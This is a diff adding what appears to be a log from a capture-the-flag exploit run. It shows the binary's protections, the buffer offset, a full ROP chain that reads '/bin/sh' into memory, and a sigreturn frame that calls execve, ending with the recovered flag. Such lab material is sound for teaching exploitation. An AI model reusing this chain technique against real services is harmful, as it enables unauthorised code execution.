@@ -1,0 +1,49 @@
+    protections: arch=amd64 RELRO=Partial canary=True NX=True PIE=False static
+    disassembly: 401978:	lea    rax,[rbp-0x30]  ->  buffer at rbp-0x30
+    offset: 56
+[*] No "/bin/sh" string in the binary: first read() it into writable memory (.bss), then execve it
+    writable address for the string: 0x4abbc0
+[*] Let pwntools find pop rdi / pop rsi / pop rdx / pop rax / syscall gadgets
+0x0000:         0x401958 pop rdx; ret
+0x0008:              0x8 [arg2] rdx = __libc_tsd_LOCALE
+0x0010:         0x401956 pop rsi; ret
+0x0018:         0x4abbc0 [arg1] rsi = 4897728
+0x0020:         0x401954 pop rdi; ret
+0x0028:              0x0 [arg0] rdi = 0
+0x0030:         0x419630 read
+0x0038:         0x42145b pop rax; ret
+0x0040:              0xf [arg0] rax = SYS_rt_sigreturn
+0x0048:         0x401324 syscall
+0x0050:              0x0 uc_flags
+0x0058:              0x0 &uc
+0x0060:              0x0 uc_stack.ss_sp
+0x0068:              0x0 uc_stack.ss_flags
+0x0070:              0x0 uc_stack.ss_size
+0x0078:              0x0 r8
+0x0080:              0x0 r9
+0x0088:              0x0 r10
+0x0090:              0x0 r11
+0x0098:              0x0 r12
+0x00a0:              0x0 r13
+0x00a8:              0x0 r14
+0x00b0:              0x0 r15
+0x00b8:         0x4abbc0 rdi
+0x00c0:              0x0 rsi
+0x00c8:              0x0 rbp
+0x00d0:              0x0 rbx
+0x00d8:              0x0 rdx
+0x00e0:             0x3b rax = SYS_execve
+0x00e8:              0x0 rcx
+0x00f0:              0x0 rsp
+0x00f8:         0x401324 syscall
+0x0100:              0x0 eflags
+0x0108:             0x33 csgsfs
+0x0110:              0x0 err
+0x0118:              0x0 trapno
+0x0120:              0x0 oldmask
+0x0128:              0x0 cr2
+0x0130:              0x0 &fpstate
+0x0138:              0x0 __reserved
+0x0140:              0x0 sigmask
+    shell output: b'FLAG{gadgets_all_the_way_down}\n'
+[+] FLAG: FLAG{gadgets_all_the_way_down}
